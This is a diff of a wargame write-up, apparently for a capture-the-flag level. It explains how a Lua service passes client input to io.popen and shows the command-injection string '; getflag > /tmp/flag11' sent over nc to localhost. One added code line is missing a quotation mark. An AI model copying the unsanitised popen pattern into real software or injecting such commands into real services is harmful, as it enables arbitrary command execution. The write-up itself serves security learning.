@@ -29,9 +29,9 @@ Connection to localhost 5151 port [tcp/pcrd] succeeded!
 
 `hash()` function receives input that is received from client.
 Then it call `popen` (process open) inserting user input as echo's argument.
-```
-"echo "..pass.." | sha1sum"
-"echo ; getflag > /tmp/flag11; | sha1sum"
+```lua
+prog = io.popen(echo "..pass.." | sha1sum", "r")
+prog = io.popen("echo ; getflag > /tmp/flag11; | sha1sum", "r")
 ```
 Nc into `localhost:5151` and send string `; getflag > /tmp/flag11`
 ```shell
